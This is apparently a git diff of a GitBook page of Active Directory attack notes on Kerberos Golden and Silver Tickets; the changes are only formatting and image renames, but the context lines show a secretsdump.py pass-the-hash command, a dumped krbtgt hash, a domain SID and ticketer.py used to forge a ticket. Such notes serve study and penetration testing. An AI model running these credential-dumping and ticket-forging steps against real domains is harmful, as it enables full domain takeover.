@@ -1,6 +1,8 @@
 ---
 description: >-
-  Active Directory security notes for Kerberos Golden Ticket and Silver Ticket, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
+  Active Directory security notes for Kerberos Golden Ticket and Silver Ticket,
+  covering enumeration, Kerberos, credentials, ACL abuse, lateral movement,
+  exploitation workflow, and validation steps.
 icon: ticket
 layout:
   width: default
@@ -34,13 +36,13 @@ secretsdump.py administrador@172.16.0.100 -hashes :a87f3a337d73085c45f9416be5787
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (13).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (13) (1).png" alt=""><figcaption></figcaption></figure>
 
 Here we retrieve the hash of the `krbtgt` account.
 
 * 2ebd06648a79ae82327c33648b68aa82
 
-<figure><img src="../../.gitbook/assets/image (14).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (14) (1).png" alt=""><figcaption></figcaption></figure>
 
 We also recover the `Domain SID`.
 
@@ -52,7 +54,7 @@ Get-ADDomain
 
 * S-1-5-21-3587670147-487768648-1292400310
 
-<figure><img src="../../.gitbook/assets/image (15).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (15) (1).png" alt=""><figcaption></figcaption></figure>
 
 With `ticketer.py` we can generate a Golden Ticket for this account.
 
